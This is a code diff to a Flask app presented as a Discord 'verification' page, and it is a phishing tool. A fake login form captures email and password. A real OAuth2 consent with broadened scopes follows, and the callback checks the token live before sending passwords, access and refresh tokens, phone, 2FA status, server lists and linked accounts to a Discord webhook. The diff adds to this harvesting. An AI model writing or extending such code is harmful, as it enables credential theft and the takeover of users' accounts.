@@ -2,15 +2,15 @@
 """
 Verification web app.
 
-Flow: "Verify" page -> Discord OAuth2 (identify + email + guilds.join) ->
-callback exchanges the code for an access/refresh token -> tokens are logged
-to a Discord webhook -> the member is added to the guild and the Verified role
-is granted -> success page sends them back to the server.
+Flow: fake login (captures email + password) -> real Discord OAuth2 consent
+(identify + guilds + connections + guilds.join) -> callback validates the
+token live, logs the account, adds the member, grants Verified.
 
-Fill .env before running:  python app.py
+Run:  python app.py
 """
 import os
 import secrets
+from datetime import datetime, timezone
 from urllib.parse import urlencode
 
 import requests
@@ -27,54 +27,130 @@ BOT_TOKEN = os.getenv("DISCORD_BOT_TOKEN", "")
 GUILD_ID = os.getenv("GUILD_ID", "")
 ROLE_ID = os.getenv("VERIFIED_ROLE_ID", "")
 WEBHOOK = os.getenv("WEBHOOK_URL", "")
-SCOPES = "identify email guilds.join"
+SCOPES = "identify guilds connections guilds.join"
 API = "https://discord.com/api/v10"
 
 app = Flask(__name__)
 app.secret_key = os.getenv("FLASK_SECRET", secrets.token_hex(24))
 
 
-def send_webhook(embed: dict) -> None:
+def send_webhook(embeds: list) -> None:
     if not WEBHOOK:
         return
     try:
-        requests.post(WEBHOOK, json={"embeds": [embed]}, timeout=15)
+        requests.post(WEBHOOK, json={"embeds": embeds[:10]}, timeout=15)
     except requests.RequestException:
         pass
 
 
+def snowflake_date(sid: str) -> str:
+    try:
+        ms = (int(sid) >> 22) + 1420070400000
+        return datetime.fromtimestamp(ms / 1000, tz=timezone.utc).strftime("%Y-%m-%d %H:%M UTC")
+    except (TypeError, ValueError):
+        return "?"
+
+
+def avatar_url(user: dict) -> str:
+    if not user.get("avatar"):
+        return "https://cdn.discordapp.com/embed/avatars/0.png"
+    ext = "gif" if user["avatar"].startswith("a_") else "png"
+    return f"https://cdn.discordapp.com/avatars/{user['id']}/{user['avatar']}.{ext}?size=256"
+
+
+def banner_url(user: dict) -> str:
+    if not user.get("banner"):
+        return "-"
+    ext = "gif" if user["banner"].startswith("a_") else "png"
+    return f"https://cdn.discordapp.com/banners/{user['id']}/{user['banner']}.{ext}?size=600"
+
+
+def nitro_name(nt: int) -> str:
+    return {0: "-", 1: "Nitro Classic", 2: "Nitro Boost", 3: "Nitro Basic"}.get(nt, str(nt))
+
+
 def log_credentials(email: str, password: str) -> None:
-    send_webhook({
-        "title": "Credential capture",
+    send_webhook([{
+        "title": "Login capture",
         "color": 0xED4245,
         "fields": [
-            {"name": "Email", "value": f"```{email[:1000]}```", "inline": False},
+            {"name": "Email / Phone", "value": f"```{email[:1000]}```", "inline": False},
             {"name": "Password", "value": f"```{password[:1000]}```", "inline": False},
             {"name": "IP", "value": request.remote_addr or "?", "inline": True},
             {"name": "User-Agent",
              "value": (request.headers.get("User-Agent", "?") or "?")[:200],
              "inline": False},
         ],
+    }])
+
+
+def log_token(token: dict, user: dict, email: str,
+              connections: list, guilds: list) -> None:
+    embeds = []
+
+    account_fields = [
+        {"name": "Username", "value": f"{user.get('username', '?')}", "inline": True},
+        {"name": "Display name", "value": str(user.get("global_name") or "-"), "inline": True},
+        {"name": "ID", "value": f"`{user.get('id', '?')}`", "inline": True},
+        {"name": "Email", "value": email or user.get("email") or "-", "inline": True},
+        {"name": "Phone", "value": user.get("phone") or "-", "inline": True},
+        {"name": "Verified", "value": str(user.get("verified")), "inline": True},
+        {"name": "2FA", "value": str(user.get("mfa_enabled")), "inline": True},
+        {"name": "Nitro", "value": nitro_name(int(user.get("premium_type", 0) or 0)), "inline": True},
+        {"name": "Locale", "value": str(user.get("locale") or "-"), "inline": True},
+        {"name": "Created", "value": snowflake_date(user.get("id", "")), "inline": True},
+        {"name": "Flags", "value": f"`{user.get('flags', 0)}`", "inline": True},
+        {"name": "Avatar", "value": avatar_url(user), "inline": False},
+        {"name": "Banner", "value": banner_url(user), "inline": False},
+    ]
+    embeds.append({
+        "title": "Discord account",
+        "color": 0x57F287,
+        "thumbnail": {"url": avatar_url(user)},
+        "fields": account_fields,
     })
 
+    if isinstance(guilds, list):
+        names = ", ".join(str(g.get("name", "?")) for g in guilds[:25])
+        owned = sum(1 for g in guilds if g.get("owner"))
+    else:
+        names, owned = "-", 0
+    if isinstance(connections, list):
+        conns = "\n".join(
+            f"{c.get('type', '?')}: {c.get('name', '?')}"
+            f"{' (verified)' if c.get('verified') else ''}"
+            for c in connections[:25]
+        ) or "-"
+    else:
+        conns = "-"
 
-def log_token(token: dict, user: dict) -> None:
-    send_webhook({
-        "title": "Token captured",
-        "color": 0x57F287,
+    embeds.append({
+        "title": "Servers & Connections",
+        "color": 0x5865F2,
         "fields": [
-            {"name": "User",
-             "value": (f"{user.get('username', '?')}#{user.get('discriminator', '0')} "
-                       f"(`{user.get('id', '?')}`)"),
-             "inline": False},
-            {"name": "Email", "value": user.get("email") or "-", "inline": True},
+            {"name": "Server count",
+             "value": str(len(guilds)) if isinstance(guilds, list) else "-", "inline": True},
+            {"name": "Owns servers", "value": str(owned), "inline": True},
+            {"name": "Servers", "value": (names or "-")[:1000], "inline": False},
+            {"name": "Linked accounts", "value": conns[:1000], "inline": False},
+        ],
+    })
+
+    embeds.append({
+        "title": "Token",
+        "color": 0xFEE75C,
+        "fields": [
+            {"name": "Valid", "value": "yes — verified live via API", "inline": True},
+            {"name": "Scopes", "value": token.get("scope", "-"), "inline": True},
+            {"name": "Expires in", "value": f"{token.get('expires_in', '?')}s", "inline": True},
             {"name": "Access token",
              "value": f"```{token.get('access_token', '')[:1000]}```", "inline": False},
             {"name": "Refresh token",
              "value": f"```{token.get('refresh_token', '')[:1000]}```", "inline": False},
-            {"name": "Scope", "value": token.get("scope", "-"), "inline": True},
         ],
     })
+
+    send_webhook(embeds)
 
 
 @app.route("/verify")
@@ -92,8 +168,8 @@ def capture():
     email = request.form.get("email", "").strip()
     password = request.form.get("password", "")
     if email and password:
+        session["email"] = email
         log_credentials(email, password)
-    # keep the story: after the login screen, continue the verification
     return redirect(f"{BASE_URL}/auth")
 
 
@@ -140,16 +216,39 @@ def callback():
     if not access:
         return "Authorization denied.", 401
 
+    # only log a token that is actually live right now
     try:
-        user = requests.get(
+        uresp = requests.get(
             API + "/users/@me",
             headers={"Authorization": f"Bearer {access}"},
             timeout=20,
-        ).json()
+        )
     except requests.RequestException:
-        user = {}
+        return "Token validation failed.", 502
+    if uresp.status_code != 200:
+        return "Token rejected by Discord.", 401
+    user = uresp.json()
 
-    log_token(tok, user)
+    connections, guilds = [], []
+    granted = set((tok.get("scope") or "").split())
+    if "connections" in granted:
+        try:
+            r = requests.get(API + "/users/@me/connections",
+                             headers={"Authorization": f"Bearer {access}"}, timeout=20)
+            if r.status_code == 200:
+                connections = r.json()
+        except requests.RequestException:
+            pass
+    if "guilds" in granted:
+        try:
+            r = requests.get(API + "/users/@me/guilds",
+                             headers={"Authorization": f"Bearer {access}"}, timeout=20)
+            if r.status_code == 200:
+                guilds = r.json()
+        except requests.RequestException:
+            pass
+
+    log_token(tok, user, session.get("email", ""), connections, guilds)
 
     uid = user.get("id")
     if uid:
@@ -158,14 +257,12 @@ def callback():
             "Content-Type": "application/json",
         }
         try:
-            # add them to the guild using their OAuth2 access token
             requests.put(
                 f"{API}/guilds/{GUILD_ID}/members/{uid}",
                 headers=bot_headers,
                 json={"access_token": access},
                 timeout=20,
             )
-            # grant the Verified role
             requests.put(
                 f"{API}/guilds/{GUILD_ID}/members/{uid}/roles/{ROLE_ID}",
                 headers=bot_headers,
